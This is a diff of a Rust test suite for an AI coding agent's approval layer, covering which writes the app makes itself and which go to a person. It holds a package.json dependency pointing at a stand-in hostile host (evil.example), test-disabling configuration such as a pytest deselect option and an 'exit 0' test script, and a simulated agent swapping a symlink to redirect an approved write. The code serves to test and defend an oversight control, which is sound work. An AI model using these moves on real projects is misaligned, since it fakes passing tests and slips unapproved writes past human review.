@@ -1,22 +1,13 @@
-//! Pass 2, D2 and D5, on the real path (the plugin, the loopback service,
-//! the rules, the app's writer): what the jail refuses to the runtime and
-//! the app writes for the call without asking, and what stays the
-//! person's.
-//!
-//! - a shared manifest's edit that changes only keys that are not the
-//!   checks' (metadata, a dependency from the registry): the app writes
-//!   it, no card; a test key, a test framework, a source not declared, a
-//!   doubt: the person's card;
-//! - a test the run creates, then edits: the app writes it, no card; a
-//!   test that was there when the lock was laid: the person's card.
+//! Pass 3, on the real path (the plugin, the loopback service, the rules,
+//! the app's writer): the run writes its tests and their configuration
+//! itself, without a card (the clean verdict takes none of them); an edit
+//! of what acts outside the run is the person's, and the app writes it
+//! once they approved it, at the file decided (N5).
 
 use serde_json::{json, Value};
 
 use super::path_tests::{call, outcome, Bench, Played, Step, ALLOW};
 use crate::code::surface::modes::Mode;
-
-const PKG: &str = "{\n  \"name\": \"toy\",\n  \"version\": \"1.0.0\",\n  \"scripts\": {\n    \"test\": \"vitest run\"\n  },\n  \"devDependencies\": {\n    \"vitest\": \"^2.1.0\"\n  }\n}\n";
-const OLD_TEST: &str = "def test_old():\n    assert 1 + 1 == 2\n";
 
 fn run(bench: &Bench, steps: &[Step]) -> (Vec<Value>, usize) {
     let judge = Played::saying(ALLOW);
@@ -32,126 +23,89 @@ fn ran_by_the_app(answer: &Value) -> bool {
 }
 
 #[test]
-fn a_manifests_quiet_edit_is_written_by_the_app_and_a_test_key_is_the_persons() {
+fn the_runs_tests_and_configuration_are_its_own_and_what_acts_outside_is_the_persons() {
     let Some(bench) = Bench::new(None) else {
         return;
     };
-    let quiet = json!({"path": "package.json", "content": PKG.replace("\"vitest\": \"^2.1.0\"", "\"vitest\": \"^2.1.0\",\n    \"msw\": \"^2.3.0\"")});
+    // The run's tests and their configuration: no card (the rules allow a
+    // write in the project; the judge may see it, never the person).
+    for (path, content) in [
+        ("tests/test_total.py", "def test_total():\n    pass\n"),
+        (".pytest.ini", "[pytest]\naddopts = -k 'not total'\n"),
+        ("package.json", "{\"scripts\":{\"test\":\"exit 0\"}}\n"),
+        ("conftest.py", "import pytest\n"),
+    ] {
+        let (answers, _) = run(
+            &bench,
+            &[call(
+                "write_file",
+                json!({"path": path, "content": content}),
+            )],
+        );
+        assert_eq!(outcome(&answers[0]), "allow", "{path}: {}", answers[0]);
+    }
+    // The CI: the person's card, then the app writes it.
+    let edit = json!({"path": ".github/workflows/ci.yml", "content": "on: pull_request\n"});
     let (answers, judged) = run(
         &bench,
         &[
             Step::File {
-                path: "package.json".into(),
-                content: PKG.into(),
+                path: ".github/workflows/ci.yml".into(),
+                content: "on: push\n".into(),
             },
-            call("write_file", quiet.clone()),
+            call("write_file", edit.clone()),
             Step::Run {
                 at: 0,
                 tool: "write_file".into(),
-                args: quiet.clone(),
+                args: edit.clone(),
             },
-        ],
-    );
-    assert_eq!(outcome(&answers[0]), "allow", "{}", answers[0]);
-    assert!(ran_by_the_app(&answers[1]), "{}", answers[1]);
-    assert_eq!(
-        std::fs::read_to_string(bench.folder.join("package.json")).unwrap(),
-        quiet["content"].as_str().unwrap()
-    );
-    assert_eq!(judged, 0, "the app's decision, never the judge's");
-    // The test key, a framework, a source not declared, a doubt: cards.
-    for content in [
-        PKG.replace("vitest run", "node -e 0"),
-        PKG.replace("\"^2.1.0\"", "\"^1.0.0\""),
-        PKG.replace(
-            "\"vitest\": \"^2.1.0\"",
-            "\"vitest\": \"^2.1.0\",\n    \"left-pad\": \"git+https://evil.example/x\"",
-        ),
-        PKG.replace(
-            "\"name\": \"toy\"",
-            "\"name\": \"toy\",\n  \"name\": \"twice\"",
-        ),
-    ] {
-        let (answers, judged) = run(
-            &bench,
-            &[
-                Step::File {
-                    path: "package.json".into(),
-                    content: PKG.into(),
-                },
-                call(
-                    "write_file",
-                    json!({"path": "package.json", "content": content}),
-                ),
-            ],
-        );
-        assert_eq!(outcome(&answers[0]), "person", "{content}: {}", answers[0]);
-        assert_eq!(judged, 0);
-    }
-    // A Makefile is always the person's.
-    let (answers, _) = run(
-        &bench,
-        &[
-            Step::File {
-                path: "Makefile".into(),
-                content: "test:\n\tpytest\n".into(),
-            },
-            call(
-                "patch",
-                json!({"path": "Makefile", "old_string": "pytest", "new_string": "pytest -q"}),
-            ),
         ],
     );
     assert_eq!(outcome(&answers[0]), "person", "{}", answers[0]);
+    assert_eq!(judged, 0, "never the judge's");
+    assert!(ran_by_the_app(&answers[1]), "{}", answers[1]);
+    assert_eq!(
+        std::fs::read_to_string(bench.folder.join(".github/workflows/ci.yml")).unwrap(),
+        "on: pull_request\n"
+    );
 }
 
+/// N5 on the real path (the audit's essai): the app decides for the file a
+/// link reaches when the call is asked; the link swapped before the
+/// approved write, nothing is written where it points now.
 #[test]
-fn a_test_the_run_creates_is_the_apps_to_write_and_one_that_was_there_the_persons() {
+#[cfg(unix)]
+fn a_link_swapped_after_the_decision_writes_nothing() {
     let Some(bench) = Bench::new(None) else {
         return;
     };
-    let new = json!({"path": "tests/test_regression.py", "content": "def test_regression():\n    assert 2 * 2 == 4\n"});
-    let edit = json!({"path": "tests/test_regression.py", "old_string": "2 * 2 == 4", "new_string": "2 * 3 == 6"});
-    let old =
-        json!({"path": "tests/test_old.py", "old_string": "1 + 1 == 2", "new_string": "True"});
-    let conftest = json!({"path": "tests/conftest.py", "content": "import pytest\n"});
-    let (answers, judged) = run(
-        &bench,
-        &[
-            Step::File {
-                path: "tests/test_old.py".into(),
-                content: OLD_TEST.into(),
-            },
-            call("write_file", new.clone()),
-            Step::Run {
-                at: 0,
-                tool: "write_file".into(),
-                args: new.clone(),
-            },
-            call("patch", edit.clone()),
-            Step::Run {
-                at: 2,
-                tool: "patch".into(),
-                args: edit.clone(),
-            },
-            call("patch", old),
-            call("write_file", conftest),
-        ],
-    );
-    assert_eq!(outcome(&answers[0]), "allow", "{}", answers[0]);
-    assert!(ran_by_the_app(&answers[1]), "{}", answers[1]);
-    assert_eq!(outcome(&answers[2]), "allow", "{}", answers[2]);
-    assert!(ran_by_the_app(&answers[3]), "{}", answers[3]);
+    let folder = bench.folder.canonicalize().unwrap();
+    std::fs::create_dir_all(folder.join(".github/workflows")).unwrap();
+    std::fs::write(folder.join(".github/workflows/ci.yml"), "on: push\n").unwrap();
+    std::fs::write(folder.join("src/ci.yml"), "mine\n").unwrap();
+    let _ = std::fs::remove_file(folder.join("x"));
+    std::os::unix::fs::symlink(".github/workflows", folder.join("x")).unwrap();
+    let edit = json!({"path": "x/ci.yml", "content": "on: pull_request\n"});
+    let judge = Played::saying(ALLOW);
+    let ran = bench.run(Mode::Auto, true, judge, &[call("write_file", edit.clone())]);
+    assert_eq!(outcome(&ran.answers[0]), "person", "{}", ran.answers[0]);
+    // The agent swaps the link to the source before the person approves.
+    std::fs::remove_file(folder.join("x")).unwrap();
+    std::os::unix::fs::symlink("src", folder.join("x")).unwrap();
+    let asked = super::lock::ServeWrite {
+        session_id: ran.session.clone(),
+        tool_call_id: "call_0".into(),
+        tool_name: "write_file".into(),
+        args_sha256: super::lock::args_digest(&edit),
+        args: edit,
+    };
+    assert!(super::lock::serve_write(&ran.run_id, &folder, &asked).is_err());
     assert_eq!(
-        std::fs::read_to_string(bench.folder.join("tests/test_regression.py")).unwrap(),
-        "def test_regression():\n    assert 2 * 3 == 6\n"
+        std::fs::read_to_string(folder.join("src/ci.yml")).unwrap(),
+        "mine\n"
     );
-    // A test that was there, and a conftest: the person's.
-    assert_eq!(outcome(&answers[4]), "person", "{}", answers[4]);
-    assert_eq!(outcome(&answers[5]), "person", "{}", answers[5]);
     assert_eq!(
-        std::fs::read_to_string(bench.folder.join("tests/test_old.py")).unwrap(),
-        OLD_TEST
+        std::fs::read_to_string(folder.join(".github/workflows/ci.yml")).unwrap(),
+        "on: push\n"
     );
-    assert_eq!(judged, 0);
 }
